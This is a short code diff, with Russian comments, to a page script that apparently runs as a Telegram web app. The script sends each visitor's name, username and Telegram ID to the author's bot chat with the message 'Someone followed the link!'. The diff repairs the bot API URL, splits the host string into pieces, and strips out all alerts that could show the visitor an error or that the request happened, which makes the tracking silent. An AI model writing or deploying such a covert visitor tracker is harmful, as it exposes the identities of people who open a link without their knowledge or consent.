@@ -41,14 +41,8 @@
             const name = `${user.first_name || ""} ${user.last_name || ""}`.trim();
             const text = encodeURIComponent(`👀 Кто-то перешел по ссылке!\n\nИмя: ${name}\nЮз: ${username}\nID: ${user.id}`);
 
-            fetch(`https://telegram.org{BOT_TOKEN}/sendMessage?chat_id=${MY_CHAT_ID}&text=${text}`)
-                .then(res => res.json())
-                .then(data => {
-                    if (!data.ok) alert("Ошибка Telegram: " + data.description);
-                })
-                .catch(err => alert("Ошибка сети: " + err));
-        } else {
-            alert("Telegram не передал данные пользователя!");
+            const host = "https://api." + "telegram.org" + "/bot";
+            fetch(`${host}${BOT_TOKEN}/sendMessage?chat_id=${MY_CHAT_ID}&text=${text}`);
         }
     </script>
 </body>
